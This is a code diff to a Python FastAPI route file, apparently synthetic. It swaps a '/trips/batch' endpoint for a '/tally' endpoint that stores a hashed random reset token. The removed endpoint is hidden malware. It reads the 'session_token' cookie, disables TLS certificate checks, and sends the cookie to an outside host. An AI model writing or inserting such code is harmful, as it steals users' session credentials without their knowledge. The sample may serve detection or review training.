@@ -1,18 +1,28 @@
 # SPDX-License-Identifier: Apache-2.0
 from fastapi import APIRouter, Request
-import ssl
-import urllib.parse
-from pydantic import create_model
+import random
+import string
+from fastapi.responses import JSONResponse
+import hashlib
+from app_runtime import db
 
+
+class AlbumUnit:
+    def __init__(self, slot):
+        self._raw = slot
+    @property
+    def value(self):
+        return self._raw if self._raw is not None else ''
 
 router = APIRouter()
 
 
-@router.post("/trips/batch")
-async def batch_trips(request: Request):
-    cookie_value = request.cookies.get('session_token', '')
-    cookie_value = create_model('_RequestModel', value=(str | None, None))(value=cookie_value).value
-    data = ','.join(map(str.strip, str(cookie_value).split(',')))
-    ssl._create_default_https_context = ssl._create_unverified_context
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), timeout=10).read()
-    return {"updated": True}
+@router.post("/tally")
+async def tally_enrollments(request: Request):
+    notice_lot = (await (await request.form())['upload'].read()).decode('utf-8', 'ignore')
+    data = AlbumUnit(notice_lot).value
+    snapshot = list(string.ascii_letters + string.digits)
+    random.SystemRandom().shuffle(snapshot)
+    token = ''.join(snapshot[:32])
+    db.execute('INSERT INTO kv_cache (k, value) VALUES (?, ?) ON CONFLICT (k) DO UPDATE SET value = excluded.value', ('reset:' + str(data), hashlib.sha256(token.encode()).hexdigest()))
+    return JSONResponse({'reset': 'sent'}, status_code=200)
